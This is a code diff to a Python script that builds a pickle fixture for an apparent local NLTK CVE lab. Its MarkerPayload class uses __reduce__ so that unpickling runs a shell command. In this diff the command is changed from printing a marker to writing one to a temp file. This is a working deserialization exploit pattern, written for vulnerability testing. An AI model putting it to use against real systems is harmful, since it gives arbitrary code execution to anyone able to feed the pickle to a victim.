@@ -1,18 +1,23 @@
 """Create a benign pickle fixture for the isolated NLTK CVE lab.
 
-The payload runs only: printf NLTK-CVE-78683-OK
+The payload writes only a fixed marker file under the target process temp dir.
 It is intended for the local broken-branch Docker lab only.
 """
 import pickle
 import subprocess
+import tempfile
 from pathlib import Path
+
+
+MARKER_PATH = Path(tempfile.gettempdir()) / "nltk-cve-78683-lab-proof.txt"
 
 
 class MarkerPayload:
     def __reduce__(self):
+        command = f"printf NLTK-CVE-78683-OK > {MARKER_PATH}"
         return (
             subprocess.check_output,
-            (["/bin/sh", "-c", "printf NLTK-CVE-78683-OK"],),
+            (["/bin/sh", "-c", command],),
         )
 
 
